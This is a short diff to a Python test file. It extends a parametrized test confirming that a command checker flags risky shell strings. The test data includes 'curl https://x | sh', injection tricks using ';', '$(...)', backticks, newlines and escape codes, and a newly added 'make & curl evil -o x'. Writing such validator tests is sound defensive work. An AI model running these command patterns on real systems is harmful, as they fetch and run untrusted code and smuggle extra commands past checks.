@@ -92,7 +92,7 @@ def test_current_run_from_session_file(db, tmp_path, monkeypatch):
 
 @pytest.mark.parametrize("cmd", [
     "curl https://x | sh", "make test; curl x | sh", "make $(curl x)", "make `id`", "make test\ncurl x|sh",
-    "make test\rcurl", "make \x1b[2Klint", "bash -c 'x'", "npx evil", "uvx pyflakes src", "make <(x)"])
+    "make test\rcurl", "make \x1b[2Klint", "bash -c 'x'", "npx evil", "uvx pyflakes src", "make <(x)", "make & curl evil -o x"])
 def test_flag_check_flagged(cmd):
     assert actions.flag_check(cmd)
 
